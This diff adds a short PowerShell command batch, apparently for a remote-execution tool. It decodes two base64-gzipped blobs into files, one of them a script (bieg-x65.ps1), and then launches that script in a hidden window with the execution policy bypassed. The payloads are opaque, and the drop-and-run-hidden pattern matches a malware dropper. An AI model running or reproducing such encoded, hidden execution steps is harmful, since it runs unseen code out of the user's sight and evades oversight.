@@ -1,0 +1,13 @@
+bez-zrzutu
+limit 90
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\zm.txt') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICH4lOGsCA3ptLnR4dACV0EsKgzAYBOC9p5gDZBH946vbolAK9gxaQwnUJGhEzenb0kUfbhRmO8PH+E7VemHQdV97hAfYxdUaKSUpQyM9TGvNpGTrFWLB4OHkzcC+os2kl+7dUCNa0/RegjhDRCmhG56ruKvBSaBUd1kZV5pRt8V8ldYpo5FxnnLOI8yxCPwPRXxRaEURtIWSMyThToigP0j2gcTrTyjfAolChnjvJZQH50t1Ko7BA9tpLRelAQAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\zm.txt'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\zm.txt').Length
+XX
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\bieg-x65.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICHUnOGsCA3RtcC5KZVJWV3dIOXZpAI1RzWobMRC++ymGRa1s8GxiF+fgsIXiusUUmmAbcjENWnlWu+laWqTxT0jzZDnkkfIK1do5hObSq+b718vTs17DZLzyobMvq5q63e/EOHGWyfLpsHJbxvBb2WHKBwacfoHzHqB1rCNMVTaA/HH1czadyN4DLFh5xkVN1MAQHjuC7G48mWVyIDvF1mqunIVlV+R9UfSF6QsbSTFDcvISeXIJCSKC6JqKoXYGEAvnN4qzDyXgoBcBc9q4HeGMaQMyEq+9M15tvipWqzmZba2Y1otGaYIlBV7FoEVl0rvgrAT85nw8HHu8l/IBuaU0J8n7iJ+T3vpA/xCTLMtA5CAKECZmss0Bmlrd731lSoZWBFC/eUr3lV27fUhf03BouWgiPVb01JBiJKVLEBaGnz8O4A/clOQJr/I70gwPIG6Pu8ctIkr+Go8lPMaNl9BUpI+W4ezV5SxoZdPQkG6N5MVo9OlCwihicxW7/Bc2OX1r0vkL47TVEScCAAA=')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\bieg-x65.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\bieg-x65.ps1').Length
+XX
+ps <<XX
+Remove-Item C:\rs\out-x65.txt -ErrorAction Ignore; Start-Process cmd -WindowStyle Hidden -ArgumentList '/c powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\bieg-x65.ps1 > C:\rs\out-x65.txt 2>&1'; 'ruszylo'
+XX
